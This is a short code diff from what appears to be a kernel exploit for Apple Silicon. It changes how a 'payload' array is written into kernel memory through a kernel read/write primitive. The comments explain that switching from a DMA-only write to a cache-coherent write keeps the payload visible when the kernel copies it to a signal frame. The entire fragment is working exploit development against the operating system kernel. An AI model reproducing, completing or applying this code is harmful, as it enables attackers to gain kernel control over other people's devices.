@@ -3089,13 +3089,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             int total = nq * nCopies;
             int wP = 0, wS = -1, wA = -1;
             if (canInject) {
-                // v253: quiesce REMOVED — it drains the ANE session and
-                // unloads the F2-B template, making subsequent sWb fail
-                // with KRWStatusPrimitiveFailed (-4).  Apple Silicon
-                // unified memory is DMA-coherent without explicit flush.
+                // v254: payload via sW (coherent — quiesce+retry) so the
+                // CPU sees the string when the kernel copies it to the
+                // signal frame.  sWb (DMA-only) left zeros in CPU cache.
+                // Triggers via sWb: the template is reloaded after sW.
                 for (int k = 0; k < total; k++) {
-                    if (sWb(bSaved + 0x98 + (uint64_t)k * 8,
-                            payload[k]) ==
+                    if (sW(bSaved + 0x98 + (uint64_t)k * 8,
+                           payload[k]) ==
                         KRWStatusOK) {
                         wP++;
                     }
